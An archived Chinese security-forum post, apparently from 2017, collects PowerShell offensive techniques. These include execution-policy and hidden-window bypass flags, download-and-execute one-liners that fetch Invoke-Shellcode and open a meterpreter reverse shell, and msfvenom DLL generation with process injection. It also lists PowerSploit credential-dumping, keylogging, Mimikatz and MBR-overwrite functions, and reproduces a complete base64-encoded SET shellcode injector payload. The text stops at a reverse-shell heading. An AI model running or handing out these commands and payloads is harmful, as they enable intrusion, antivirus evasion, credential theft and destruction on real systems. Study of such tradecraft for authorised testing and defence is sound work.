@@ -1,0 +1,348 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' file:; style-src 'self' 'unsafe-inline'; script-src 'self'; base-uri 'none'; form-action 'self' file:">
+<title>Powershell在渗透测试中的技巧总结 · ParrotSec 中文社区</title><link rel="icon" href="../../../uploads/default/original/1X/eb84ebb9b07176c8f852466e6c8b17a1e4495f96.png"><link rel="stylesheet" href="../../../style.css"><script src="../../../base.js"></script>
+</head><body><svg xmlns="http://www.w3.org/2000/svg" style="display:none">
+<symbol id="search" viewBox="0 0 24 24"><circle cx="10" cy="10" r="7.6"/><path d="m16 16 6 6"/></symbol>
+<symbol id="sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v3m0 16v3M1 12h3m16 0h3M4 4l2 2m12 12 2 2M4 20l2-2M18 6l2-2"/></symbol>
+<symbol id="moon" viewBox="0 0 24 24"><path d="M21 14.5A9.7 9.7 0 0 1 9.5 3 9.5 9.5 0 1 0 21 14.5Z"/></symbol>
+<symbol id="heart" viewBox="0 0 24 24"><path d="M12 21S2 14.6 2 8a5.4 5.4 0 0 1 10-2 5.4 5.4 0 0 1 10 2c0 6.6-10 13-10 13Z"/></symbol>
+<symbol id="reply" viewBox="0 0 24 24"><path d="M5 17a8 8 0 0 1-3-6c0-5 4-8 10-8s10 3.5 10 8-4 8-10 8q-1.5 0-3-.4L4 21Z"/></symbol>
+<symbol id="shuffle" viewBox="0 0 24 24"><path d="M2 5h3c6 0 7 14 13 14h4m-3-3 3 3-3 3M2 19h3c6 0 7-14 13-14h4m-3-3 3 3-3 3"/></symbol></svg><header class="top"><div class="wrap bar"><a class="brand" href="../../../archive.html"><img src="../../../uploads/default/original/1X/505ecd3c18e525c1e7c4433f0c0c98382d1ba53a.png" alt="">ParrotSec<span>中文社区</span></a>
+<form role="search" action="../../../archive.html"><svg aria-hidden="true"><use href="#search"/></svg><input name="q" type="search" aria-label="搜索主题、回复或作者" placeholder="搜索主题、回复或作者" autocomplete="off"></form><button class="mode" aria-label="切换到浅色"><svg aria-hidden="true"><use href="#sun"/></svg></button></div></header><main class="wrap thread"><nav class="crumbs"><a href="../../../archive.html">← 全部主题</a> / <a href="../../../archive.html?cat=7"><i class="dot" style="background:#6694ec"></i>渗透测试相关</a></nav><h1>Powershell在渗透测试中的技巧总结</h1>
+<div class="summary">2017-12-20　·　1 条回复　·　4,945 次浏览　powershell</div><article id="p1" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2017-12-20 15:53</time><a href="#p1" class="number">#1</a></div><div class="text"><p><em>挖个坑慢慢填,明年应该能写完。。</em></p>
+<h2>PowerShell在渗透中的优势:</h2>
+<ul>
+<li>Win7以上系统默认安装</li>
+<li>PowerShell脚本可以运行在内存中</li>
+<li>几乎不会触发杀毒软件</li>
+<li>可以调用.NET类</li>
+<li>利用用户口令(查询活动目录)</li>
+<li>可以用来管理活动目录</li>
+<li>远程执行PowerShell脚本</li>
+<li>使Windows脚本攻击更加容易</li>
+</ul>
+<hr>
+<h1>小技巧</h1>
+<hr>
+<h2>参数</h2>
+<ul>
+<li>
+<code>-Exec Bypass</code>:绕过执行安全保护</li>
+</ul>
+<p><em>这个参数非常重要,默认PowerShell的安全策略不允许运行命令和文件，通过这个参数可以绕过任何一个安全保护规则</em></p>
+<ul>
+<li>
+<p><code>-Nonl</code>:非交互模式,PowerShell不提供用户交互式提示符</p>
+</li>
+<li>
+<p><code>-NoProfile</code>或者<code>-NoP</code>:Powershell不加载当前用户的配置</p>
+</li>
+<li>
+<p><code>-noexit</code>:执行后不退出shell,对于键盘记录这类脚本非常重要</p>
+</li>
+<li>
+<p><code>-W Hidden</code>:设置窗口，将命令窗口保持隐藏</p>
+</li>
+</ul>
+<hr>
+<h2>命令</h2>
+<h3>下载并执行脚本</h3>
+<p>从服务器上下载PowerShell脚本,并执行脚本</p>
+<pre><code>powershell "-NoP -NonI -W Hidden -Exec Bypass IEX (New-Object Net.WebClient).DownloadString('[PowerShell URL]'); [Parameters]"
+</code></pre>
+<p>如下载并执行Meterpreter PowerShell脚本</p>
+<pre><code>powershell "-NoP -NonI -W Hidden -Exec Bypass IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/cheetz/PowerSploit/master/CodeExecution/Invoke--Shellcode.ps1'); Invoke-Shellcode -Payload windows/meterpreter/reverse_https -Lhost 192.168.1.2 -Lport 80"
+</code></pre>
+<h3>下载并执行文件</h3>
+<p>在本地执行文件</p>
+<pre><code>powershell -NoP -Nonl -W Hidden -Exec Bypass -Command "&amp; {Import-Module[Path and File of PowerShell];[Parameters]}"
+</code></pre>
+<h3>运行和编码PowerShell脚本</h3>
+<p>如使用base64编码PowerShell脚本</p>
+<pre><code>powershell -NoP -NonI -W Hidden -Exec Bypass -enc[Base64 Code]
+</code></pre>
+<h1>PowerShell脚本利用工具</h1>
+<ul>
+<li><a href="https://github.com/PowerShellMafia/PowerSploit" rel="noopener noreferrer nofollow ugc">Powersploit</a></li>
+<li><a href="https://github.com/samratashok/nishang" rel="noopener noreferrer nofollow ugc">Nishang</a></li>
+<li><a href="https://github.com/cheetz/Easy-P" rel="noopener noreferrer nofollow ugc">Easy-P</a></li>
+<li><a href="https://github.com/trustedsec/social-engineer-toolkit" rel="noopener noreferrer nofollow ugc">SET</a></li>
+<li>Metasploit</li>
+</ul>
+<h2>Powersploit</h2>
+<p>PowerSploit是Microsoft PowerShell模块的集合，可用于在评估的所有阶段帮助渗透测试人员。<br>
+PowerSploit由以下模块和脚本组成：</p>
+<h3>CodeExecution</h3>
+<p>下载脚本</p>
+<pre><code>IEX (New-Object Net.WebClient).DownloadString("http://192.168.102.1/PowerSploit/CodeExecution/Invoke-DllInjection.ps1")
+</code></pre>
+<p>用metasploit生成一个dll文件</p>
+<pre><code>sudo msfvenom -p windows/meterpreter/reverse_tcp lhost=192.168.102.1 lport=4444 -f dll -o /var/www/html/PowerSploit/test.dll
+</code></pre>
+<p>然后我们去下载下来这个dll文件</p>
+<pre><code>IEX (New-Object Net.WebClient).DownloadString("http://192.168.102.1/PowerSploit/test.dll")（不可用此方法下载，需手动下载）
+刚刚注入进程的时候我们就启动了一个新的进程，这次我们就注入到现有的进程中
+我们就注入到3632这个进程中，
+</code></pre>
+<pre><code>Invoke-DllInjection -ProcessID 3632 -Dll .\test.dll
+</code></pre>
+<p>注意切换模块，我们用的是reverse_tcp这个payload</p>
+<p>切换完成，开始监听，这边执行</p>
+<h3>ScriptModification</h3>
+<p>修改和/或准备要在受损机器上执行的脚本。</p>
+<pre><code>Out-EncodedCommand
+</code></pre>
+<p>压缩，Base-64编码，并为PowerShell有效负载脚本生成命令行输出。</p>
+<pre><code>Out-CompressedDll
+</code></pre>
+<p>压缩，Base-64编码，并输出生成的代码来加载内存中的受管dll。</p>
+<pre><code>Out-EncryptedScript
+</code></pre>
+<p>加密文本文件/脚本。</p>
+<pre><code>Remove-Comments
+</code></pre>
+<p>从脚本中删除注释和额外的空白。</p>
+<h3>Persistence</h3>
+<p>将持久性功能添加到PowerShell脚本</p>
+<pre><code>New-UserPersistenceOption
+</code></pre>
+<p>为添加持久性功能配置用户级别的持久性选项。</p>
+<pre><code>New-ElevatedPersistenceOption
+</code></pre>
+<p>为“添加持久性”功能配置提升的持久性选项。</p>
+<pre><code>Add-Persistence
+</code></pre>
+<p>将持久性功能添加到脚本。</p>
+<pre><code>Install-SSP
+</code></pre>
+<p>安装安全支持提供程序（SSP）dll。</p>
+<pre><code>Get-SecurityPackages
+</code></pre>
+<p>枚举所有加载的安全软件包（SSP）。</p>
+<h3>AntivirusBypass</h3>
+<p>Antivirus并没有对抗PowerShell的机会！<br>
+Find-AntivirusSignature<br>
+使用与“class101”中的DSplit相同的方法定位单个字节Antivirus签名。</p>
+<h3>Exfiltration</h3>
+<h4>你所有的数据都属于我！</h4>
+<pre><code>Invoke-TokenManipulation
+</code></pre>
+<p>列出可用的登录标记。与其他用户登录令牌创建进程，并模拟当前线程中的登录令牌。</p>
+<pre><code>Invoke-CredentialInjection
+</code></pre>
+<p>使用明文凭据创建登录而不触发可疑事件ID 4648（显式凭据登录）。</p>
+<pre><code>Invoke-NinjaCopy
+</code></pre>
+<p>通过读取原始卷并解析NTFS结构来复制NTFS分区卷中的文件。</p>
+<pre><code>Invoke-Mimikatz
+</code></pre>
+<p>使用PowerShell在内存中反射加载Mimikatz 2.0。可用于转储凭据而不写入任何内容到磁盘。可以用于Mimikatz提供的任何功能。</p>
+<pre><code>Get-Keystrokes
+</code></pre>
+<p>记录按键，时间和活动窗口。</p>
+<pre><code>Get-GPPPassword
+</code></pre>
+<p>检索通过组策略首选项推送的帐户的明文密码和其他信息。</p>
+<pre><code>Get-GPPAutologon
+</code></pre>
+<p>如果通过组策略首选项推送，则从registry.xml中检索自动登录用户名和密码。</p>
+<pre><code>Get-TimedScreenshot
+</code></pre>
+<p>一种以固定间隔拍摄屏幕截图并将其保存到文件夹的功能。</p>
+<pre><code>New-VolumeShadowCopy
+</code></pre>
+<p>创建新卷卷影副本。</p>
+<pre><code>Get-VolumeShadowCopy
+</code></pre>
+<p>列出所有本地卷影副本的设备路径。</p>
+<pre><code>Mount-VolumeShadowCopy
+</code></pre>
+<p>装入卷影副本。</p>
+<pre><code>Remove-VolumeShadowCopy
+</code></pre>
+<p>删除卷影副本。</p>
+<pre><code>Get-VaultCredential
+</code></pre>
+<p>显示Windows Vault凭证对象，包括明文Web凭证。</p>
+<pre><code>Out-Minidump
+</code></pre>
+<p>生成进程的全内存小型转储。</p>
+<pre><code>'GET-MicrophoneAudio'
+</code></pre>
+<p>从系统麦克风录制音频并保存到磁盘</p>
+<h3>Mayhem</h3>
+<p>造成PowerShell的普遍混乱。</p>
+<pre><code>Set-MasterBootRecord
+</code></pre>
+<p>概念验证码，用您选择的信息覆盖主引导记录。</p>
+<pre><code>Set-CriticalProcess
+</code></pre>
+<p>退出PowerShell后，机器会蓝屏。</p>
+<pre><code>Privesc
+</code></pre>
+<p>帮助提升目标权限的工具。</p>
+<pre><code>PowerUp
+</code></pre>
+<p>清除共同特权升级检查的房子，以及一些武器载体。</p>
+<h3>Privesc</h3>
+<p>帮助进行渗透测试侦察阶段的工具。</p>
+<pre><code>Invoke-Portscan
+</code></pre>
+<p>是否使用常规套接字进行简单端口扫描，基于（漂亮）nmap上的宽松。</p>
+<pre><code>Get-HttpStatus
+</code></pre>
+<p>当提供字典文件时，返回指定路径的HTTP状态代码和完整URL。</p>
+<pre><code>Invoke-ReverseDnsLookup
+</code></pre>
+<p>扫描DNS PTR记录的IP地址范围。</p>
+<pre><code>PowerView
+</code></pre>
+<p>PowerView是执行网络和Windows域枚举和利用的一系列功能。</p>
+<h3>Recon</h3>
+<p>用于帮助进行渗透测试侦察阶段的字典集合。字典来自以下来源。</p>
+<p>admin.txt - <code>http://cirt.net/nikto2/</code><br>
+generic.txt - <code>http://sourceforge.net/projects/yokoso/files/yokoso-0.1/</code><br>
+sharepoint.txt - <code>http://www.stachliu.com/resources/tools/sharepoint-hacking-diggity-project/</code></p>
+<h3>Recon\Dictionaries</h3>
+<p>除非另有明确说明，否则PowerSploit项目和所有单独脚本均受<a href="https://raw.github.com/mattifestation/PowerSploit/master/LICENSE" rel="noopener noreferrer nofollow ugc">BSD 3-Clause许可。</a></p>
+<h3>用法</h3>
+<p>有关详细的使用信息，请参阅每个脚本中基于注释的帮助。</p>
+<p>要安装此模块，请将整个PowerSploit文件夹放入其中一个模块目录中。<code>$ Env：PSModulePath</code> 环境变量中列出了默认的PowerShell模块路径。</p>
+<p>默认的每用户模块路径为：<code>“$ Env：HomeDrive $ Env：HOMEPATH \ Documents \ WindowsPowerShell \ Modules”</code> 默认的计算机级模块路径为：<code>“$ Env：windir \ System32 \ WindowsPowerShell \ v1.0 \ Modules”`</code></p>
+<p>要使用该模块，请键入</p>
+<pre><code>Import-Module PowerSploit
+</code></pre>
+<p>要查看导入的命令，请键入</p>
+<pre><code>Get-Command -Module PowerSploit
+</code></pre>
+<p>如果您正在运行PowerShell v3并且想要删除令人讨厌的“您是否真的想运行从Internet下载的脚本”警告，那么一旦您将PowerSploit放入模块路径中，请运行以下单行命令：</p>
+<pre><code>$Env:PSModulePath.Split(';') | % { if ( Test-Path (Join-Path $_ PowerSploit) ) {Get-ChildItem $_ -Recurse | Unblock-File} }
+</code></pre>
+<p>为了获得每个单独命令的帮助，Get-Help是你的朋友。</p>
+<p>注意：这个模块中包含的工具全都设计成可以单独运行。将它们包含在模块中简单地增加了便携性。</p>
+<h2>Nishang</h2>
+<h2>Easy-P</h2>
+<h2>SET</h2>
+<p>SET的PowerShell攻击payload在<code>Social-Engineering Attacks-&gt;Powershell Attack Vectors</code>选项中</p>
+<p>运行SET:</p>
+<pre><code>sudo setookit
+</code></pre>
+<pre><code> Select from the menu:
+
+   1) Social-Engineering Attacks
+   2) Penetration Testing (Fast-Track)
+   3) Third Party Modules
+   4) Update the Social-Engineer Toolkit
+   5) Update SET configuration
+   6) Help, Credits, and About
+
+  99) Exit the Social-Engineer Toolkit
+
+set&gt; 
+</code></pre>
+<p>输入1选择<code>Social-Engineering Attacks</code></p>
+<pre><code> Select from the menu:
+
+   1) Spear-Phishing Attack Vectors
+   2) Website Attack Vectors
+   3) Infectious Media Generator
+   4) Create a Payload and Listener
+   5) Mass Mailer Attack
+   6) Arduino-Based Attack Vector
+   7) Wireless Access Point Attack Vector
+   8) QRCode Generator Attack Vector
+   9) Powershell Attack Vectors
+  10) SMS Spoofing Attack Vector
+  11) Third Party Modules
+
+  99) Return back to the main menu.
+
+</code></pre>
+<p>输入9选择<code>Powershell Attack Vectors</code></p>
+<pre><code>The Powershell Attack Vector module allows you to create PowerShell specific attacks. These attacks will allow you to use PowerShell which is available by default in all operating systems Windows Vista and above. PowerShell provides a fruitful  landscape for deploying payloads and performing functions that  do not get triggered by preventative technologies.
+
+   1) Powershell Alphanumeric Shellcode Injector
+   2) Powershell Reverse Shell
+   3) Powershell Bind Shell
+   4) Powershell Dump SAM Database
+
+  99) Return to Main Menu
+
+</code></pre>
+<p>这4个选项使用方法都很简单区别是1会直接生成PowerShell一句话反弹的payload，而2和3会生成powershell脚本，需要目标下载执行</p>
+<h3>Powershell Alphanumeric Shellcode Injector</h3>
+<p>输入<code>1</code>选择<code>Powershell Alphanumeric Shellcode Injector</code></p>
+<p>然后输入回连的lhost和lport(默认443),payload是meterpreter的reverse_https</p>
+<pre><code>set:powershell&gt;1
+Enter the IPAddress or DNS name for the reverse host: 192.168.1.1
+set:powershell&gt; Enter the port for the reverse [443]:4455
+[*] Prepping the payload for delivery and injecting alphanumeric shellcode...
+[*] Generating x86-based powershell injection code...
+[*] Reverse_HTTPS takes a few seconds to calculate..One moment..
+No encoder or badchars specified, outputting raw payload
+Payload size: 355 bytes
+Final size of c file: 1516 bytes
+[*] Finished generating powershell injection bypass.
+[*] Encoded to bypass execution restriction policy...
+[*] If you want the powershell commands and attack, they are exported to /root/.set/reports/powershell/
+set&gt; Do you want to start the listener now [yes/no]: : 
+</code></pre>
+<p>生成完成后会询问是否启动监听(msf的handler)</p>
+<p>生成完成之后会将payload以txt格式保存到<code>/root/.set/reports/powershell/</code>目录下</p>
+<p>如样例中的payload为:</p>
+<pre><code>powershell -w 1 -C "sv vC -;sv b ec;sv ui ((gv vC).value.toString()+(gv b).value.toString());powershell (gv ui).value.toString() 'JABTAFkAIAA9ACAAJwAkAEYAeAAgAD0AIAAnACcAWwBEAGwAbABJAG0AcABvAHIAdAAoACIAawBlAHIAbgBlAGwAMwAyAC4AZABsAGwAIgApAF0AcAB1AGIAbABpAGMAIABzAHQAYQB0AGkAYwAgAGUAeAB0AGUAcgBuACAASQBuAHQAUAB0AHIAIABWAGkAcgB0AHUAYQBsAEEAbABsAG8AYwAoAEkAbgB0AFAAdAByACAAbABwAEEAZABkAHIAZQBzAHMALAAgAHUAaQBuAHQAIABkAHcAUwBpAHoAZQAsACAAdQBpAG4AdAAgAGYAbABBAGwAbABvAGMAYQB0AGkAbwBuAFQAeQBwAGUALAAgAHUAaQBuAHQAIABmAGwAUAByAG8AdABlAGMAdAApADsAWwBEAGwAbABJAG0AcABvAHIAdAAoACIAawBlAHIAbgBlAGwAMwAyAC4AZABsAGwAIgApAF0AcAB1AGIAbABpAGMAIABzAHQAYQB0AGkAYwAgAGUAeAB0AGUAcgBuACAASQBuAHQAUAB0AHIAIABDAHIAZQBhAHQAZQBUAGgAcgBlAGEAZAAoAEkAbgB0AFAAdAByACAAbABwAFQAaAByAGUAYQBkAEEAdAB0AHIAaQBiAHUAdABlAHMALAAgAHUAaQBuAHQAIABkAHcAUwB0AGEAYwBrAFMAaQB6AGUALAAgAEkAbgB0AFAAdAByACAAbABwAFMAdABhAHIAdABBAGQAZAByAGUAcwBzACwAIABJAG4AdABQAHQAcgAgAGwAcABQAGEAcgBhAG0AZQB0AGUAcgAsACAAdQBpAG4AdAAgAGQAdwBDAHIAZQBhAHQAaQBvAG4ARgBsAGEAZwBzACwAIABJAG4AdABQAHQAcgAgAGwAcABUAGgAcgBlAGEAZABJAGQAKQA7AFsARABsAGwASQBtAHAAbwByAHQAKAAiAG0AcwB2AGMAcgB0AC4AZABsAGwAIgApAF0AcAB1AGIAbABpAGMAIABzAHQAYQB0AGkAYwAgAGUAeAB0AGUAcgBuACAASQBuAHQAUAB0AHIAIABtAGUAbQBzAGUAdAAoAEkAbgB0AFAAdAByACAAZABlAHMAdAAsACAAdQBpAG4AdAAgAHMAcgBjACwAIAB1AGkAbgB0ACAAYwBvAHUAbgB0ACkAOwAnACcAOwAkAFUAWgAgAD0AIABBAGQAZAAtAFQAeQBwAGUAIAAtAG0AZQBtAGIAZQByAEQAZQBmAGkAbgBpAHQAaQBvAG4AIAAkAEYAeAAgAC0ATgBhAG0AZQAgACIAVwBpAG4AMwAyACIAIAAtAG4AYQBtAGUAcwBwAGEAYwBlACAAVwBpAG4AMwAyAEYAdQBuAGMAdABpAG8AbgBzACAALQBwAGEAcwBzAHQAaAByAHUAOwBbAEIAeQB0AGUAWwBdAF0AOwBbAEIAeQB0AGUAWwBdAF0AJABVAFoAeAAgAD0AIAAwAHgAZgBjACwAMAB4AGUAOAAsADAAeAA4ADIALAAwAHgAMAAwACwAMAB4ADAAMAAsADAAeAAwADAALAAwAHgANgAwACwAMAB4ADgAOQAsADAAeABlADUALAAwAHgAMwAxACwAMAB4AGMAMAAsADAAeAA2ADQALAAwAHgAOABiACwAMAB4ADUAMAAsADAAeAAzADAALAAwAHgAOABiACwAMAB4ADUAMgAsADAAeAAwAGMALAAwAHgAOABiACwAMAB4ADUAMgAsADAAeAAxADQALAAwAHgAOABiACwAMAB4ADcAMgAsADAAeAAyADgALAAwAHgAMABmACwAMAB4AGIANwAsADAAeAA0AGEALAAwAHgAMgA2ACwAMAB4ADMAMQAsADAAeABmAGYALAAwAHgAYQBjACwAMAB4ADMAYwAsADAAeAA2ADEALAAwAHgANwBjACwAMAB4ADAAMgAsADAAeAAyAGMALAAwAHgAMgAwACwAMAB4AGMAMQAsADAAeABjAGYALAAwAHgAMABkACwAMAB4ADAAMQAsADAAeABjADcALAAwAHgAZQAyACwAMAB4AGYAMgAsADAAeAA1ADIALAAwAHgANQA3ACwAMAB4ADgAYgAsADAAeAA1ADIALAAwAHgAMQAwACwAMAB4ADgAYgAsADAAeAA0AGEALAAwAHgAMwBjACwAMAB4ADgAYgAsADAAeAA0AGMALAAwAHgAMQAxACwAMAB4ADcAOAAsADAAeABlADMALAAwAHgANAA4ACwAMAB4ADAAMQAsADAAeABkADEALAAwAHgANQAxACwAMAB4ADgAYgAsADAAeAA1ADkALAAwAHgAMgAwACwAMAB4ADAAMQAsADAAeABkADMALAAwAHgAOABiACwAMAB4ADQAOQAsADAAeAAxADgALAAwAHgAZQAzACwAMAB4ADMAYQAsADAAeAA0ADkALAAwAHgAOABiACwAMAB4ADMANAAsADAAeAA4AGIALAAwAHgAMAAxACwAMAB4AGQANgAsADAAeAAzADEALAAwAHgAZgBmACwAMAB4AGEAYwAsADAAeABjADEALAAwAHgAYwBmACwAMAB4ADAAZAAsADAAeAAwADEALAAwAHgAYwA3ACwAMAB4ADMAOAAsADAAeABlADAALAAwAHgANwA1ACwAMAB4AGYANgAsADAAeAAwADMALAAwAHgANwBkACwAMAB4AGYAOAAsADAAeAAzAGIALAAwAHgANwBkACwAMAB4ADIANAAsADAAeAA3ADUALAAwAHgAZQA0ACwAMAB4ADUAOAAsADAAeAA4AGIALAAwAHgANQA4ACwAMAB4ADIANAAsADAAeAAwADEALAAwAHgAZAAzACwAMAB4ADYANgAsADAAeAA4AGIALAAwAHgAMABjACwAMAB4ADQAYgAsADAAeAA4AGIALAAwAHgANQA4ACwAMAB4ADEAYwAsADAAeAAwADEALAAwAHgAZAAzACwAMAB4ADgAYgAsADAAeAAwADQALAAwAHgAOABiACwAMAB4ADAAMQAsADAAeABkADAALAAwAHgAOAA5ACwAMAB4ADQANAAsADAAeAAyADQALAAwAHgAMgA0ACwAMAB4ADUAYgAsADAAeAA1AGIALAAwAHgANgAxACwAMAB4ADUAOQAsADAAeAA1AGEALAAwAHgANQAxACwAMAB4AGYAZgAsADAAeABlADAALAAwAHgANQBmACwAMAB4ADUAZgAsADAAeAA1AGEALAAwAHgAOABiACwAMAB4ADEAMgAsADAAeABlAGIALAAwAHgAOABkACwAMAB4ADUAZAAsADAAeAA2ADgALAAwAHgANgBlACwAMAB4ADYANQAsADAAeAA3ADQALAAwAHgAMAAwACwAMAB4ADYAOAAsADAAeAA3ADcALAAwAHgANgA5ACwAMAB4ADYAZQAsADAAeAA2ADkALAAwAHgANQA0ACwAMAB4ADYAOAAsADAAeAA0AGMALAAwAHgANwA3ACwAMAB4ADIANgAsADAAeAAwADcALAAwAHgAZgBmACwAMAB4AGQANQAsADAAeAAzADEALAAwAHgAZABiACwAMAB4ADUAMwAsADAAeAA1ADMALAAwAHgANQAzACwAMAB4ADUAMwAsADAAeAA1ADMALAAwAHgANgA4ACwAMAB4ADMAYQAsADAAeAA1ADYALAAwAHgANwA5ACwAMAB4AGEANwAsADAAeABmAGYALAAwAHgAZAA1ACwAMAB4ADUAMwAsADAAeAA1ADMALAAwAHgANgBhACwAMAB4ADAAMwAsADAAeAA1ADMALAAwAHgANQAzACwAMAB4ADYAOAAsADAAeAA2ADcALAAwAHgAMQAxACwAMAB4ADAAMAAsADAAeAAwADAALAAwAHgAZQA4ACwAMAB4ADkAOAAsADAAeAAwADAALAAwAHgAMAAwACwAMAB4ADAAMAAsADAAeAAyAGYALAAwAHgANAA2ACwAMAB4ADMAMwAsADAAeAAzADIALAAwAHgANgBjACwAMAB4ADQANQAsADAAeAAwADAALAAwAHgANQAwACwAMAB4ADYAOAAsADAAeAA1ADcALAAwAHgAOAA5ACwAMAB4ADkAZgAsADAAeABjADYALAAwAHgAZgBmACwAMAB4AGQANQAsADAAeAA4ADkALAAwAHgAYwA2ACwAMAB4ADUAMwAsADAAeAA2ADgALAAwAHgAMAAwACwAMAB4ADMAMgAsADAAeABlADAALAAwAHgAOAA0ACwAMAB4ADUAMwAsADAAeAA1ADMALAAwAHgANQAzACwAMAB4ADUANwAsADAAeAA1ADMALAAwAHgANQA2ACwAMAB4ADYAOAAsADAAeABlAGIALAAwAHgANQA1ACwAMAB4ADIAZQAsADAAeAAzAGIALAAwAHgAZgBmACwAMAB4AGQANQAsADAAeAA5ADYALAAwAHgANgBhACwAMAB4ADAAYQAsADAAeAA1AGYALAAwAHgANgA4ACwAMAB4ADgAMAAsADAAeAAzADMALAAwAHgAMAAwACwAMAB4ADAAMAAsADAAeAA4ADkALAAwAHgAZQAwACwAMAB4ADYAYQAsADAAeAAwADQALAAwAHgANQAwACwAMAB4ADYAYQAsADAAeAAxAGYALAAwAHgANQA2ACwAMAB4ADYAOAAsADAAeAA3ADUALAAwAHgANAA2ACwAMAB4ADkAZQAsADAAeAA4ADYALAAwAHgAZgBmACwAMAB4AGQANQAsADAAeAA1ADMALAAwAHgANQAzACwAMAB4ADUAMwAsADAAeAA1ADMALAAwAHgANQA2ACwAMAB4ADYAOAAsADAAeAAyAGQALAAwAHgAMAA2ACwAMAB4ADEAOAAsADAAeAA3AGIALAAwAHgAZgBmACwAMAB4AGQANQAsADAAeAA4ADUALAAwAHgAYwAwACwAMAB4ADcANQAsADAAeAAxADYALAAwAHgANgA4ACwAMAB4ADgAOAAsADAAeAAxADMALAAwAHgAMAAwACwAMAB4ADAAMAAsADAAeAA2ADgALAAwAHgANAA0ACwAMAB4AGYAMAAsADAAeAAzADUALAAwAHgAZQAwACwAMAB4AGYAZgAsADAAeABkADUALAAwAHgANABmACwAMAB4ADcANQAsADAAeABjAGQALAAwAHgANgA4ACwAMAB4AGYAMAAsADAAeABiADUALAAwAHgAYQAyACwAMAB4ADUANgAsADAAeABmAGYALAAwAHgAZAA1ACwAMAB4ADYAYQAsADAAeAA0ADAALAAwAHgANgA4ACwAMAB4ADAAMAAsADAAeAAxADAALAAwAHgAMAAwACwAMAB4ADAAMAAsADAAeAA2ADgALAAwAHgAMAAwACwAMAB4ADAAMAAsADAAeAA0ADAALAAwAHgAMAAwACwAMAB4ADUAMwAsADAAeAA2ADgALAAwAHgANQA4ACwAMAB4AGEANAAsADAAeAA1ADMALAAwAHgAZQA1ACwAMAB4AGYAZgAsADAAeABkADUALAAwAHgAOQAzACwAMAB4ADUAMwAsADAAeAA1ADMALAAwAHgAOAA5ACwAMAB4AGUANwAsADAAeAA1ADcALAAwAHgANgA4ACwAMAB4ADAAMAAsADAAeAAyADAALAAwAHgAMAAwACwAMAB4ADAAMAAsADAAeAA1ADMALAAwAHgANQA2ACwAMAB4ADYAOAAsADAAeAAxADIALAAwAHgAOQA2ACwAMAB4ADgAOQAsADAAeABlADIALAAwAHgAZgBmACwAMAB4AGQANQAsADAAeAA4ADUALAAwAHgAYwAwACwAMAB4ADcANAAsADAAeABjAGQALAAwAHgAOABiACwAMAB4ADAANwAsADAAeAAwADEALAAwAHgAYwAzACwAMAB4ADgANQAsADAAeABjADAALAAwAHgANwA1ACwAMAB4AGUANQAsADAAeAA1ADgALAAwAHgAYwAzACwAMAB4ADUAZgAsADAAeABlADgALAAwAHgANgA5ACwAMAB4AGYAZgAsADAAeABmAGYALAAwAHgAZgBmACwAMAB4ADMAMQAsADAAeAAzADkALAAwAHgAMwAyACwAMAB4ADIAZQAsADAAeAAzADEALAAwAHgAMwA2ACwAMAB4ADMAOAAsADAAeAAyAGUALAAwAHgAMwAxACwAMAB4ADIAZQAsADAAeAAzADEALAAwAHgAMAAwADsAJAB1AEgAIAA9ACAAMAB4ADEAMAAwADAAOwBpAGYAIAAoACQAVQBaAHgALgBMAGUAbgBnAHQAaAAgAC0AZwB0ACAAMAB4ADEAMAAwADAAKQB7ACQAdQBIACAAPQAgACQAVQBaAHgALgBMAGUAbgBnAHQAaAB9ADsAJABNAGsAPQAkAFUAWgA6ADoAVgBpAHIAdAB1AGEAbABBAGwAbABvAGMAKAAwACwAMAB4ADEAMAAwADAALAAkAHUASAAsADAAeAA0ADAAKQA7AGYAbwByACAAKAAkAEwASAA9ADAAOwAkAEwASAAgAC0AbABlACAAKAAkAFUAWgB4AC4ATABlAG4AZwB0AGgALQAxACkAOwAkAEwASAArACsAKQAgAHsAJABVAFoAOgA6AG0AZQBtAHMAZQB0ACgAWwBJAG4AdABQAHQAcgBdACgAJABNAGsALgBUAG8ASQBuAHQAMwAyACgAKQArACQATABIACkALAAgACQAVQBaAHgAWwAkAEwASABdACwAIAAxACkAfQA7ACQAVQBaADoAOgBDAHIAZQBhAHQAZQBUAGgAcgBlAGEAZAAoADAALAAwACwAJABNAGsALAAwACwAMAAsADAAKQA7AGYAbwByACAAKAA7ACkAewBTAHQAYQByAHQALQBTAGwAZQBlAHAAIAA2ADAAfQA7ACcAOwAkAHQAdwAgAD0AIABbAFMAeQBzAHQAZQBtAC4AQwBvAG4AdgBlAHIAdABdADoAOgBUAG8AQgBhAHMAZQA2ADQAUwB0AHIAaQBuAGcAKABbAFMAeQBzAHQAZQBtAC4AVABlAHgAdAAuAEUAbgBjAG8AZABpAG4AZwBdADoAOgBVAG4AaQBjAG8AZABlAC4ARwBlAHQAQgB5AHQAZQBzACgAJABTAFkAKQApADsAJABPAHMAIAA9ACAAIgAtAGUAYwAgACIAOwBpAGYAKABbAEkAbgB0AFAAdAByAF0AOgA6AFMAaQB6AGUAIAAtAGUAcQAgADgAKQB7ACQAcwBDACAAPQAgACQAZQBuAHYAOgBTAHkAcwB0AGUAbQBSAG8AbwB0ACAAKwAgACIAXABzAHkAcwB3AG8AdwA2ADQAXABXAGkAbgBkAG8AdwBzAFAAbwB3AGUAcgBTAGgAZQBsAGwAXAB2ADEALgAwAFwAcABvAHcAZQByAHMAaABlAGwAbAAiADsAaQBlAHgAIAAiACYAIAAkAHMAQwAgACQATwBzACAAJAB0AHcAIgB9AGUAbABzAGUAewA7AGkAZQB4ACAAIgAmACAAcABvAHcAZQByAHMAaABlAGwAbAAgACQATwBzACAAJAB0AHcAIgA7AH0A'"
+</code></pre>
+<p>在目标主机执行payload即可在监听机器收到反弹shell(前提启动了监听)</p>
+<h3>Powershell Reverse Shell</h3>
